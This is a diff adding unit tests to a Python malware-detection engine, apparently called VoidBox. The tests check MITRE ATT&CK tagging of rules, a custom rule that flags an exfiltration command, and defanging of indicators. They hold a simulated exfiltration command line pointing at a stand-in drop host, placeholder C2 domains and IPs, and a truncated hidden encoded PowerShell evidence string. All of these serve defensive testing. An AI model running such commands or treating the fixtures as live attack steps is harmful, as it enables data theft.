@@ -517,6 +517,133 @@ class VoidBoxTestSuite(unittest.TestCase):
         engine2.evaluate_event(ev_silent)
         self.assertIn("SUSP_EVASION_SLEEP_OR_VM", {h.rule_id for h in engine2.get_hits()})
 
+    def test_mitre_attack_ids_on_all_rules(self) -> None:
+        import re
+
+        mitre_re = re.compile(r"^T\d{4}(?:\.\d{3})?$")
+        bus = EventBus()
+        engine = HeuristicEngine(bus)
+        catalog = engine.get_rules_catalog()
+        # Includes built-in RULES_CATALOG plus rules/community_rules.json
+        self.assertGreater(len(catalog), len(RULES_CATALOG))
+        for rule in catalog:
+            if rule.verdict_tier in (VerdictStatus.SUSPICIOUS, VerdictStatus.DANGEROUS):
+                self.assertRegex(
+                    rule.mitre_id,
+                    mitre_re,
+                    f"Rule {rule.rule_id} missing valid MITRE ATT&CK ID: {rule.mitre_id!r}",
+                )
+                self.assertTrue(rule.mitre_tactic, f"Rule {rule.rule_id} missing mitre_tactic")
+
+    def test_external_custom_rules_json_loader_and_eval(self) -> None:
+        custom_dir = self.tmp_path / "custom_rules"
+        custom_dir.mkdir(parents=True, exist_ok=True)
+        (custom_dir / "my_custom.json").write_text(
+            json.dumps(
+                {
+                    "schema_version": 1,
+                    "rules": [
+                        {
+                            "rule_id": "CUSTOM_EXFIL_MARKER",
+                            "title": "Custom Exfiltration Tool Invocation",
+                            "verdict_tier": "DANGEROUS",
+                            "score_delta": 65,
+                            "mitre_id": "T1041",
+                            "mitre_tactic": "Exfiltration",
+                            "description": "Detects custom test exfil command.",
+                            "example": "exfil_tool --upload",
+                            "categories": ["PROCESS"],
+                            "pattern": r"exfil_tool\s+--upload",
+                        }
+                    ],
+                }
+            ),
+            encoding="utf-8",
+        )
+
+        bus = EventBus()
+        engine = HeuristicEngine(bus, custom_rule_dirs=[custom_dir])
+        engine.set_initial_running_good(0.0)
+        ev = bus.emit(
+            EventCategory.PROCESS,
+            Severity.INFO,
+            "PROCESS_SPAWN",
+            "Spawned exfil_tool --upload https://drop.invalid",
+            pid=7777,
+            process_name="exfil_tool.exe",
+            details={"cmdline": "exfil_tool --upload https://drop.invalid"},
+        )
+        engine.evaluate_event(ev)
+        hits = {h.rule_id: h for h in engine.get_hits()}
+        self.assertIn("CUSTOM_EXFIL_MARKER", hits)
+        self.assertEqual(hits["CUSTOM_EXFIL_MARKER"].mitre_id, "T1041")
+        self.assertEqual(engine.get_status(), VerdictStatus.DANGEROUS)
+
+    def test_defanged_iocs_and_compact_ai_prompt(self) -> None:
+        from voidbox.core.exporter import (
+            build_ai_markdown_report,
+            build_compact_ai_prompt,
+            defang_domain,
+            defang_ip,
+            defang_url,
+            extract_defanged_iocs,
+        )
+        from voidbox.core.models import DnsQueryInfo, HeuristicHit, NetworkConnInfo, SessionSummary
+
+        self.assertEqual(defang_url("https://evil.example.com/drop.ps1"), "hxxps://evil[.]example[.]com/drop.ps1")
+        self.assertEqual(defang_url("http://198.51.100.42:8080/a"), "hxxp://198[.]51[.]100[.]42:8080/a")
+        self.assertEqual(defang_ip("198.51.100.42"), "198[.]51[.]100[.]42")
+        self.assertEqual(defang_domain("c2.bad-domain.xyz"), "c2[.]bad-domain[.]xyz")
+
+        summary = SessionSummary(
+            session_id="voidbox_test_v11",
+            started_iso="2026-11-30T08:00:00Z",
+            final_verdict=VerdictStatus.DANGEROUS,
+            final_score=95,
+            verdict_reason="Encoded PowerShell",
+            heuristic_hits=[
+                HeuristicHit(
+                    rule_id="DANG_ENCODED_HIDDEN_PS",
+                    title="Hidden and Encoded PowerShell Execution",
+                    verdict_tier=VerdictStatus.DANGEROUS,
+                    score_delta=50,
+                    first_seen_ms=120.0,
+                    evidence="powershell -w hidden -enc ...",
+                    mitre_id="T1059.001",
+                    mitre_tactic="Execution",
+                )
+            ],
+            connections=[
+                NetworkConnInfo(
+                    key="1",
+                    pid=4000,
+                    process_name="powershell.exe",
+                    protocol="TCP",
+                    local_ip="10.0.0.5",
+                    local_port=51000,
+                    remote_ip="198.51.100.42",
+                    remote_port=443,
+                    domain="c2.bad-domain.xyz",
+                    state="ESTABLISHED",
+                )
+            ],
+            dns_queries=[DnsQueryInfo(domain="c2.bad-domain.xyz", record_type="A", resolved_ips=["198.51.100.42"])],
+        )
+
+        iocs = extract_defanged_iocs(summary)
+        self.assertIn("198[.]51[.]100[.]42", iocs["ips"])
+        self.assertIn("c2[.]bad-domain[.]xyz", iocs["domains"])
+
+        md = build_ai_markdown_report(summary)
+        self.assertIn("T1059.001", md)
+        self.assertIn("## 12. Defanged IOCs (Safe to Share)", md)
+        self.assertIn("198[.]51[.]100[.]42", md)
+
+        prompt = build_compact_ai_prompt(summary, max_chars=4000)
+        self.assertLessEqual(len(prompt), 4000)
+        self.assertIn("T1059.001", prompt)
+        self.assertIn("198[.]51[.]100[.]42", prompt)
+
 
 if __name__ == "__main__":
     unittest.main()
